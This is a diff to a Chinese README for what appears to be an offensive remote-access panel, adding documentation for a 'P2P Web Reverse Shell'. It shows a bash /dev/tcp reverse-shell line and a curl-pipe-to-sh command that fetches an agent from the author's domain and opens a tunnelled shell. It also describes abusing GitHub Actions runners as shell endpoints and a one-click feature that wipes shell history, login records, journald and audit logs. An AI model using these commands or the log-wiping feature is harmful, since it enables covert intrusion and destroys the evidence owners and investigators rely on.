@@ -268,6 +268,47 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 
 ![云回连面板：一键启动后的网页终端](img/rsh-demo.png)
 
+#### P2P Web Reverse Shell 特性总览
+
+不需要公网 IP，也不需要在路由器/防火墙上开任何入站端口：浏览器 ⇄ 本服务 ⇄ Cloudflare 隧道 ⇄ 对端，两端都是主动外连，链路上没有监听在公网的 shell。对端把 shell 反连回来，你在浏览器里用完整终端操作，所以叫 **P2P Web Reverse Shell**。
+
+```text
+浏览器 (xterm.js)
+   ⇅  WebSocket  /ws/rsh/:id
+本服务（监听 0.0.0.0:4433）
+   ⇅  Cloudflare Tunnel：rsh.51pwn.com → tcp://host.docker.internal:4433
+对端：cloudflared access tcp  +  pty 里的 bash -li / sh -li
+```
+
+**三种发起方式，任选其一**
+
+| 方式 | 动作 | 适合场景 |
+| --- | --- | --- |
+| 面板一键启动 | 「云回连 → 一键启动并回连」：开始监听 → 拉起 cloudflared（可关）→ 建公开临时仓库 → 写工作流与 pty 脚本 → 推 tag → runner 回连 | 借 GitHub Actions 免费 runner 当对端 |
+| 任意机器一条命令 | `curl -fsSL https://r18.51pwn.com \| sh` | 手上有可直接执行命令的 Linux / macOS 主机 |
+| 手动推 tag | 在自己仓库里复用同一套工作流，push `rsh-*` tag | 固定用自己的仓库或私有 runner |
+
+**对端脚本做了什么**（[`scripts/rsh-agent.sh`](scripts/rsh-agent.sh)，由本服务在 `r18.51pwn.com` 直接下发，任何路径都返回脚本）
+
+1. `cloudflared access tcp --hostname <隧道域名> --url 127.0.0.1:<临时端口>`：把远端隧道映射到本机回环端口，不需要 root，也不监听公网；
+2. 用 `pty.fork()` 起 `sh -li`（缺少完整 python3 时自动退回 `socat EXEC:...,pty`），把 pty 与该 TCP 双向桥接；
+3. 自动设置 `TERM=xterm-256color`、`COLORTERM=truecolor`、`LANG=C.UTF-8`、`PAGER=less`、`LESS=-R`，并按浏览器尺寸下发 `stty rows/cols` —— `vi`、`top`、`more`、`htop` 的快捷键、颜色、文本宽度因此与 SSH 登录一致；
+4. 退出或 Ctrl-C 时清理 cloudflared；本机缺少 cloudflared 时自动下载 Linux 版。
+
+**多路并发**：每条回连是一条独立 TCP 会话（上限 120 条），在网页里各对应一个独立浮动终端，互不干扰。窗口与连接的对应关系由会话 ID 绑定：点哪个窗口的「清理」就只推送到那个窗口，窗口重连后仍指向同一条回连。
+
+**会话即焚**：连接关闭 10 秒后，服务端把该会话从列表移除并清空其缓存的历史输出；网页列表也立即不再显示已结束的连接，不保留回连痕迹。
+
+**一键清理痕迹**：SSH 终端右上角、Netcat / 回连窗口标题栏的「清理」按钮，会把「脚本中心」里的 `清理登录痕迹`（`clean-traces`）脚本以 base64 分块写入远端临时文件后执行，执行完即删除。脚本内容统一在「脚本中心」编辑，改一次对所有终端生效；覆盖 shell / 工具历史、`wtmp`/`btmp`/`lastlog`、常见发行版系统日志、journald 与 audit，非 root 时只清当前用户痕迹。
+
+**前置条件**
+
+- Cloudflare：一条命名隧道 + 该域名的 TCP ingress 指向本服务 4433（另配一个 HTTP 域名 `r18.51pwn.com` 用于下发脚本），见下文「cloudflared 本地配置」；
+- GitHub（仅面板一键方式需要）：`gh` 已登录，令牌含 `repo`、`workflow`、`delete_repo`；
+- 本服务：监听端口与 ingress 一致；Docker 部署时把 `/var/run/docker.sock` 挂进容器，并把「执行位置」设为 `docker exec 外部容器`，借用宿主机容器里的 gh / cloudflared。
+
+> ⚠️ 该能力等价于把一台机器的 shell 交给浏览器。请只在你拥有明确授权的机器上使用，并给隧道域名配置 Cloudflare Access 服务令牌或限制来源。
+
 **cloudflared 本地配置（不涉及任何密钥 / 证书内容）**
 
 1. 在面板里启动本机监听（默认 `0.0.0.0:4433`；cloudflared 与本程序同机时可改成 `127.0.0.1`）。**cloudflared 跑在哪里**（三选一，都必须能访问这个端口）：
